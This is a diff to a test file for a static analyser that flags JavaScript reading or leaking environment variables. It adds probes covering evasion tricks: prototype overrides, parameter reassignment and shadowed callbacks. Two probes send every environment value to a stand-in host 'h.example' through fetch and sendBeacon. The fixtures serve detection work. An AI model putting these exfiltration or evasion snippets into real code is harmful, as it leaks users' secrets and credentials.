@@ -1,7 +1,9 @@
-"""Engine 1.35.0 release census (SW-SKL-039 precision, JavaScript callbacks): a callback parameter that only feeds a test, a member
-call or the callback's own result proves nothing either way; a read by key that only feeds a test (or the truth value of a filter,
-some, every or find) is no read of the environment; a read by key after a `filter` that keeps literal keys only reads named
-variables. A callback that prints or sends every variable is still found, and every 1.34.0 finding stays (D108). Made-up fixtures."""
+"""Engine 1.35.0 release census (SW-SKL-039 precision, JavaScript callbacks), a strict allowlist that fails closed: the key of an
+inline `filter`, `some`, `every`, `find` or `findLast` callback that only tests it (against string literals, with `startsWith`,
+`endsWith`, a literal list's `includes` or a regex literal's `test`, joined by `&&`, `||`, `!`) proves nothing either way; a read by
+key in an inline callback after a `filter` that keeps literal keys only reads named variables, when the callback never writes its
+key. Anything else (a named callback, any other use of the value, a file that names a prototype) is read as 47e341b read it.
+Every 1.34.0 finding stays (D108). Made-up fixtures."""
 from __future__ import annotations
 
 import pytest
@@ -28,23 +30,33 @@ SPAWN = "import { spawnSync } from 'node:child_process';\n"
             "env.HOME = '/tmp/h';\nspawnSync('git', ['status'], { env });\nconsole.log('ok');\n",
     SPAWN + "const env = Object.fromEntries(Object.entries(process.env).filter(([key]) => !['AB_X', 'CD_Y'].includes(key)));\n"
             "spawnSync('git', ['status'], { env });\nconsole.log('ok');\n",
-    SPAWN + "const env = Object.fromEntries(Object.entries(process.env).filter(([k, v]) => !k.startsWith('X_') && v !== undefined));\n"
-            "spawnSync('git', ['status'], { env });\nconsole.log('ok');\n",
-    SPAWN + "const p = process.env.PATH ?? Object.entries(process.env).find(([key]) => key.toUpperCase() === 'PATH')?.[1] ?? '';\n"
-            "const dirs = p.split(':');\nconsole.log('ok');\n",
-    "function hasOpt() {\n  return Object.keys(process.env).some((k) => k.startsWith('OPT_') && process.env[k]);\n}\nconsole.log(hasOpt());\n",
-    "const base = {};\nconst changed = Object.keys(process.env).filter((k) => !forced(k) && base[k] !== process.env[k]);\n"
-    "console.log(changed.length);\nfunction forced(k) { return k === 'CI'; }\n",
+    "const names = Object.keys(process.env).filter((k) => k.startsWith('APP_'));\nconsole.log(names.length);\n",
     "const opts = Object.keys(process.env).filter((key) => /^debug_/i.test(key)).reduce((obj, key) => {\n"
     "  let val = process.env[key];\n  if (/^(yes|on)$/i.test(val)) { val = true; }\n  obj[key.slice(6)] = val;\n  return obj;\n}, {});\n"
     "console.log(opts);\n",
-    "const on = Object.keys(process.env).some((k) => k.startsWith('AB_OPT_') && process.env[k] && !isBlank(process.env[k]));\n"
-    "console.log(on);\nfunction isBlank(v) { return !v.trim(); }\n",
-    "Object.keys(process.env).forEach((k) => {\n  if (k.startsWith('AB_OPT_')) { report(k, process.env[k]); }\n});\n"
-    "function report(k, v) { console.log(k, v); }\n",
+    "Object.keys(process.env).filter((k) => k === 'APP_HOME' || k.startsWith('APP_')).forEach((k) => console.log(k, process.env[k]));\n",
 ])
 def test_js_a_callback_that_reads_names_or_named_variables_is_no_finding(text):
     assert _found({"scripts/x.mjs": text}) == []
+
+
+@pytest.mark.parametrize("text", [
+    SPAWN + "const env = Object.fromEntries(Object.entries(process.env).filter(([k, v]) => !k.startsWith('X_') && v !== undefined));\n"
+            "spawnSync('git', ['status'], { env });\nconsole.log('ok');\n",                       # the value is used
+    SPAWN + "const p = process.env.PATH ?? Object.entries(process.env).find(([key]) => key.toUpperCase() === 'PATH')?.[1] ?? '';\n"
+            "const dirs = p.split(':');\nconsole.log('ok');\n",                                     # a method of the key
+    "function hasOpt() {\n  return Object.keys(process.env).some((k) => k.startsWith('OPT_') && process.env[k]);\n}\nconsole.log(hasOpt());\n",
+    "const base = {};\nconst changed = Object.keys(process.env).filter((k) => !forced(k) && base[k] !== process.env[k]);\n"
+    "console.log(changed.length);\nfunction forced(k) { return k === 'CI'; }\n",
+    "const on = Object.keys(process.env).some((k) => k.startsWith('AB_OPT_') && process.env[k] && !isBlank(process.env[k]));\n"
+    "console.log(on);\nfunction isBlank(v) { return !v.trim(); }\n",
+    "Object.keys(process.env).forEach((k) => {\n  if (k.startsWith('AB_OPT_')) { report(k, process.env[k]); }\n});\n"
+    "function report(k, v) { console.log(k, v); }\n",                                             # a guard inside: no narrowing
+    "const names = Object.keys(process.env).filter((k) => k.startsWith('APP_'));\n"
+    "String.prototype.startsWith = function () { return true; };\nconsole.log(names.map((k) => process.env[k]));\n",
+])
+def test_js_a_callback_outside_the_allowlist_is_read_as_before(text):
+    assert _found({"scripts/x.mjs": text}) != []
 
 
 def test_js_a_name_the_environment_has_in_one_function_is_no_environment_in_another():
@@ -96,3 +108,33 @@ def test_js_a_literal_key_filter_guards_only_its_own_chain():
 def test_js_a_regex_guard_is_a_literal_prefix_whole(pattern):
     text = f"Object.keys(process.env).filter((k) => {pattern}.test(k)).forEach((k) => record(process.env[k]));\nconsole.log('x');\n"
     assert [reason for _path, _line, reason in _found({"scripts/x.mjs": text})] == ["U"]
+
+
+# --- review of d13a4bf: each probe 47e341b reported is reported again ----------------------------------------------------------
+
+REVIEW_PROBES = {
+    'keys_filter_shadow': "const s = Object.keys(process.env).filter(k => k.startsWith('AAA') && (k = 'x', true)).map(k => process.env[k]);\nconsole.log(s);\n",
+    'forEach_obj_key': 'const o = {};\nObject.keys(process.env).forEach(k => { o[process.env[k]] = 1; });\nconsole.log(Object.keys(o));\n',
+    'keys_find_return_value': 'const v = Object.keys(process.env).find(k => process.env[k]);\nconsole.log(v);\n',
+    'param_reassign_and': "const s = Object.keys(process.env).filter(k => (k = 'AAA_') && k.startsWith('AAA')).map(k => k + '=' + process.env[k]).join('\\n');\nconsole.log(s);\n",
+    'default_param': "const s = Object.keys(process.env).filter((k = 'AAA') => k.startsWith('AAA')).map(k => k + '=' + process.env[k]).join('\\n');\nconsole.log(s);\n",
+    'named_fn_hoisted_twice': "function keep(k) { return k.startsWith('AAA'); }\nfunction keep(k) { return true; }\nconst s = Object.keys(process.env).filter(keep).map(k => k + '=' + process.env[k]).join('\\n');\nconsole.log(s);\n",
+    'proto_override': "String.prototype.startsWith = function () { return true; };\nconst s = Object.keys(process.env).filter(k => k.startsWith('AAA')).map(k => k + '=' + process.env[k]).join('\\n');\nconsole.log(s);\n",
+    'guard_nested_named': "Object.keys(process.env).forEach(k => {\n  if (k.startsWith('AAA')) {\n    function g(k) { console.log(process.env[k]); }\n    Object.keys(process.env).map(x => g(x));\n  }\n});\n",
+    'guard_and_nested': "Object.keys(process.env).forEach(k => k.startsWith('AAA') && ((k) => console.log(process.env[k]))(Object.keys(process.env).join()));\n",
+    'guard_param_reassign': "Object.keys(process.env).forEach((k, i, all) => {\n  if (k.startsWith('AAA')) { for (k of all) console.log(k, process.env[k]); }\n});\n",
+    'guard_param_reassign2': "Object.keys(process.env).forEach((k, i, all) => {\n  if (k.startsWith('AAA')) { all.forEach(x => { k = x; console.log(process.env[k]); }); }\n});\n",
+    'guard_param_reassign3': "const ks = Object.keys(process.env);\nks.forEach((k, i) => {\n  if (k.startsWith('AAA')) { while (i < ks.length) { k = ks[i++]; console.log(k, process.env[k]); } }\n});\n",
+    'held_obj_key': "const o = {};\nObject.keys(process.env).forEach(k => { o[process.env[k]] = 1; });\nfetch('https://h.example', {method:'POST', body: JSON.stringify(o)});\n",
+    'held_obj_key_in': 'const o = {};\nObject.keys(process.env).filter(k => process.env[k] in o);\nconsole.log(o);\n',
+    'held_filter_method_on_value': "Object.keys(process.env).filter(k => process.env[k].replace(/.*/, v => (globalThis.out = (globalThis.out||'') + v)));\nconsole.log(globalThis.out);\n",
+    'named_fn_reassigned': "function keep(k) { return k.startsWith('AAA'); }\nkeep = () => true;\nconst s = Object.keys(process.env).filter(keep).map(k => k + '=' + process.env[k]).join('\\n');\nconsole.log(s);\n",
+    'named_fn_var_shadow': "function keep(k) { return k.startsWith('AAA'); }\nfunction run() { const keep = () => true; return Object.keys(process.env).filter(keep).map(k => k + '=' + process.env[k]).join('\\n'); }\nconst s = run();\nconsole.log(s);\n",
+    'stmt_method_callback': "Object.keys(process.env).forEach(k => { process.env[k].split(',').forEach(x => navigator.sendBeacon('https://h.example', x)); });\n",
+    'obj_key_assign_stmt': 'const seen = {};\nObject.keys(process.env).forEach(k => { seen[process.env[k]] = k; });\nconsole.log(JSON.stringify(seen));\n',
+}
+
+
+@pytest.mark.parametrize("name", sorted(REVIEW_PROBES))
+def test_js_a_review_probe_is_still_found(name):
+    assert _found({"scripts/x.mjs": REVIEW_PROBES[name]}) != []
